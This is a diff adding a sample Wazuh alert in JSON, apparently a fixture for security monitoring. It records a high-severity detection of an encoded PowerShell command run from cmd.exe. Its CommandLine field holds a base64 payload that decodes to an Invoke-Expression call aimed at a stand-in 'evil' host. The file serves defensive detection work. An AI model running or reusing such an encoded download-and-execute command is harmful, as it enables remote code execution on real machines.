@@ -1,0 +1,20 @@
+{
+  "alert_id": "wazuh-sample-001",
+  "timestamp": "2026-04-15T10:00:00Z",
+  "severity": "high",
+  "rule_name": "Possible PowerShell encoded command (T1059.001)",
+  "agent_name": "win-dev-01",
+  "mitre_attack": [
+    {
+      "technique_id": "T1059.001",
+      "tactic": "Execution"
+    }
+  ],
+  "data": {
+    "sysmon": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "powershell -nop -enc SQBFAFgAIABpAHAAIAB3AHcAdwAuAGUAdgBpAGwA"
+    }
+  }
+}
